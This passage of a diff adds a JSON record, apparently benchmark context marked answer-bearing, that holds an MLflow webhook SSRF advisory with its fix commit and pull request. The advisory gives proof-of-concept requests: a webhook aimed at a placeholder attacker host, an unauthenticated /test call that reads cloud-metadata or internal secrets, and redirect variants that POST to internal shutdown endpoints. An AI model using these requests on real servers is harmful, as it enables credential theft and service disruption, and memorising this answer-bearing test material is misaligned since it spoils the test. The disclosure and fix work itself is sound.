{\"name\":\"neg\",\"url\":\"http://127.0.0.1:6379/\",\"events\":[{\"entity\":\"REGISTERED_MODEL\",\"action\":\"CREATED\"}]}\n\n    -> 400 {\"message\":\"Invalid webhook URL scheme: 'http'. Allowed schemes are: https.\"}\n    (an https://127.0.0.1/ variant is likewise rejected as a non-public IP)\n\n<img width=\"1154\" height=\"437\" alt=\"image\" src=\"https://github.com/user-attachments/assets/509f3a14-8774-4785-b99a-864f0b448019\" />\n\n\nStep 1 — create a webhook pointing at the attacker's public HTTPS host (passes _validate_webhook_url):\n\n    POST /api/2.0/mlflow/webhooks HTTP/1.1\n    Host: {{TARGET}}\n    Content-Type: application/json\n\n    {\"name\":\"poc\",\"url\":\"https://{{ATTACKER}}/innocent\",\"events\":[{\"entity\":\"REGISTERED_MODEL\",\"action\":\"CREATED\"}]}\n\n    -> 200 {\"webhook\":{\"webhook_id\":\"<WEBHOOK_ID>\", ... ,\"status\":\"ACTIVE\"}}\n\n<img width=\"1394\" height=\"520\" alt=\"image\" src=\"https://github.com/user-attachments/assets/9004705f-67e1-486f-a905-1f744eb3636d\" />\n\n\nStep 2 — fire it via the unauthenticated /test endpoint; the internal response body is returned:\n\n    POST /api/2.0/mlflow/webhooks/<WEBHOOK_ID>/test HTTP/1.1\n    Host: {{TARGET}}\n    Content-Type: application/json\n\n    {\"webhook_id\":\"<WEBHOOK_ID>\",\"event\":{\"entity\":\"REGISTERED_MODEL\",\"action\":\"CREATED\"}}\n\n    -> 200 {\"result\":{\"success\":true,\"response_status\":200,\n            \"response_body\":\"<contents of http://169.254.169.254/latest/meta-data/... fetched by the server>\"}}\n\n<img width=\"1399\" height=\"453\" alt=\"image\" src=\"https://github.com/user-attachments/assets/1e5bb020-0855-4be8-a53b-e97daeabf1dc\" />\n\n\nConfirmed live against mlflow==3.13.0 (default sqlite server). With the attacker host redirecting\nto a local secret service, Step 2 returned:\n    \"response_body\":\"INTERNAL_SECRET=mlflow_ssrf_proof_7f3a91\\nrole=admin\\n\"\n\nSince I don't have a cloud deployment, I placed \"my secret data\" in the same location.\n\n<img width=\"730\" height=\"208\" alt=\"image\" src=\"https://github.com/user-attachments/assets/680e1895-6d2e-4fd7-838f-c484561b6e5c\" />\n\n\n\nNotes:\n- Webhook `events` enum values must be UPPERCASE proto names (REGISTERED_MODEL, CREATED); lowercase\n  maps to ENTITY_UNSPECIFIED and 500s.\n- Default allowed scheme is https only; the first hop must be https, the redirect Location may be http.\n- Webhooks require a SQL store; the default `mlflow server` (sqlite:///mlflow.db) qualifies. No auth needed.\n\n- Credit / independent discovery: Originally reported privately by @freeman-bb via this advisory on 2026-06-12. The same vulnerability was independently discovered through code review and reported publicly by @AUTHENSOR in issue #24179 on 2026-06-26. Fixed in PR #24258. Discovery priority belongs to @freeman-bb; @AUTHENSOR is credited as an independent finder.\n\n### Impact\nAn unauthenticated attacker who can reach the tracking server makes the server issue HTTP requests to arbitrary internal/loopback/cloud-metadata endpoints and reads the responses via /test: cloud instance-metadata (e.g. AWS IMDS IAM credentials), internal-only admin services behind the network boundary, and internal port/host scanning. The event-driven delivery path gives the same SSRF blindly; /test makes it full-read. This is an incomplete fix of the PR #20747 guard, confirmed present on the latest release (3.13.0) and on master. Not a duplicate of CVE-2025-14279 (browser-side rebinding CSRF, CWE-352).\n\n### Fix\n\nFixed in https://github.com/mlflow/mlflow/pull/24258 (commit `ba94952247`), which adds connection-time SSRF protection (`SSRFProtectedHTTPAdapter`): the peer IP of each connected socket is validated against public-IP rules immediately after `connect()`, before any TLS/HTTP exchange. This covers the redirect targets as well (each redirect opens a new connection through the protected pool), closing both the 302-read and 307/308-write variants and the DNS-rebinding TOCTOU.\n\n### Redirect variants\n\nThe same missing re-validation enables two distinct primitives depending on the redirect status code:\n\n- **302 (read):** the redirect target is fetched with GET and, because `POST /api/2.0/mlflow/webhooks/{id}/test` reflects the upstream response body (`WebhookTestResult.response_body`), the attacker reads arbitrary internal HTTP responses (cloud metadata, internal services).\n- **307 / 308 (blind write):** these preserve the original POST method and body, so the attacker can POST attacker-controlled payloads into private-network management endpoints that act on POST (e.g. Docker daemon `/stop`, Elasticsearch `/_close`, Spring Boot Actuator `/shutdown`).\n\nNeither requires authentication on a default OSS server.\n\nThen add a fix reference near the top or in a \"Remediation\" note:\n\nFollow-up hardening (2026-09): four IPv6-transition bypasses of this fix were independently reported and fixed in https://github.com/mlflow/mlflow/pull/25568, released in MLflow 3.16.0. Thanks to DhiyaneshGeek and neo-ai-engineer (GHSA-7646-8p3r-42ch), kta1kri (GHSA-m56c-jhmp-2mx2), tonghuaroot (GHSA-j9pw-7jr2-x46w), and eeegoloauq (GHSA-3vv4-6hm9-pf24) for reporting.  The original is_global classifier did not decode IPv6 addresses embedding an IPv4 address, so 64:ff9b::<ip> (NAT64) and ::ffff:100.64.0.0/10 (IPv4-mapped CGNAT) could pass the guard. The SSRF guard now normalizes IPv4-mapped, 6to4, and NAT64 addresses before classification. Deployments on IPv6/NAT64 networks should upgrade to MLflow 3.16.0 or later.",
+          "source": "https://api.osv.dev/v1/vulns/GHSA-7gwp-5pfp-969j"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "ba949522477cbd5915aa55d29b0cfad7d5ddf939",
+      "authored_at": "2026-07-03T00:55:16+07:00",
+      "committed_at": "2026-07-02T17:55:16Z",
+      "message": "Fix DNS-rebinding SSRF bypass in webhook delivery (#24258)\n\nSigned-off-by: Pat Sukprasert <<email>>\nCo-authored-by: Claude <<email>>",
+      "url": "https://github.com/mlflow/mlflow/commit/ba949522477cbd5915aa55d29b0cfad7d5ddf939"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 24258,
+        "url": "https://github.com/mlflow/mlflow/pull/24258",
+        "title": "Fix DNS-rebinding SSRF bypass in webhook delivery",
+        "body": "### Security advisory\n\nFixes CVE-2026-64849 (GHSA-7gwp-5pfp-969j).\n\n### Related Issues/PRs\n\nCloses #24179\n\n### What changes are proposed in this pull request?\n\nFixes a DNS-rebinding SSRF bypass in outbound webhook delivery (reported in #24179).\n\n`_validate_webhook_url` resolves the webhook hostname via `socket.getaddrinfo` and checks that every resolved IP is public (`ip.is_global`), but it **discards the resolved IP**. The subsequent `session.post(webhook.url)` then **re-resolves the hostname independently**. This is a TOCTOU gap: a DNS-rebinding attacker can return a public IP at validation time (passing the check) and a private/link-local IP (e.g. `169.254.169.254`, `127.0.0.1`) at request time, reaching cloud instance-metadata endpoints or internal services.\n\nThis PR closes the gap by validating the peer IP of the **actual connected socket**, immediately after `connect()` returns and before any TLS handshake or HTTP data is exchanged. Because there is no second DNS resolution between the check and the request, rebinding has nothing to exploit.\n\nKey design points:\n\n- A new `SSRFProtectedHTTPAdapter` (in `mlflow/webhooks/ssrf.py`) installs urllib3 connection classes that call `sock.getpeername()` right after the TCP connect and reject non-public IPs. It is scoped **only** to the webhook delivery session, so urllib3 behavior is never altered process-wide.\n- Works for both HTTP and HTTPS. For HTTPS, `_new_conn` returns the raw TCP socket before the TLS handshake, so the IP check runs pre-TLS. TLS still runs against the original hostname, so **certificate validation is unaffected** (unlike pinning the URL to a resolved IP, which the issue correctly notes breaks HTTPS).\n- The check raises `SSRFProtectionError` (not a urllib3 exception type), so it is **not retried** and the delivery fails closed on the first attempt.\n- The existing `MLFLOW_WEBHOOK_ALLOW_PRIVATE_IPS` escape hatch is honored at connect time for local development.\n\n`_validate_webhook_url` is retained as defense-in-depth (it still rejects obviously-private URLs at creation and provides a clear error), but it is no longer the sole protection.\n\n### How is this PR tested?\n\n- [x] Existing unit/integration tests\n- [x] New unit/integration tests\n- [ ] Manual tests\n\nNew tests in `tests/webhooks/test_ssrf.py`:\n\n- The webhook session uses the SSRF-protected adapter for both schemes.\n- A simulated DNS-rebinding attack (hostname resolves to loopback at connect time via a patched `getaddrinfo`) is blocked with `SSRFProtectionError` — this is the core regression test for the reported vulnerability.\n- Direct private-IP connections are blocked by default.\n- Private IPs are allowed when `MLFLOW_WEBHOOK_ALLOW_PRIVATE_IPS=true`.\n- The SSRF error is raised once per connection (not retried).\n\nAll existing `tests/webhooks/test_delivery.py` and `tests/utils/test_validation.py` tests pass.\n\n### Does this PR require documentation update?\n\n- [x] No.\n\n### Does this PR require updating the [MLflow Skills](https://github.com/mlflow/skills) repository?\n\n- [x] No.\n\n### Release Notes\n\n#### Is this a user-facing change?\n\n- [x] Yes. Webhook delivery now validates the connected peer IP at connection time, closing a DNS-rebinding SSRF bypass that could reach private/internal or cloud-metadata endpoints.\n\n#### What component(s), interfaces, languages, and integrations does this PR affect?\n\nComponents\n\n- [x] `area/model-registry`: Model Registry service, APIs, and the fluent client calls for Model Registry\n\n<a name=\"release-note-category\"></a>\n\n#### How should the PR be classified in the release notes? Choose one:\n\n- [x] `rn/bug-fix` - A user-facing bug fix worth mentioning in the release notes\n\n#### Is this PR a critical bugfix or security fix that should go into the next patch release?\n\n- [x] This PR is critical and needs to be in the next patch release",
+        "merged_at": "2026-07-02T17:57:39Z",
+        "merge_commit_sha": "ba949522477cbd5915aa55d29b0cfad7d5ddf939"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-14T13:32:18+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
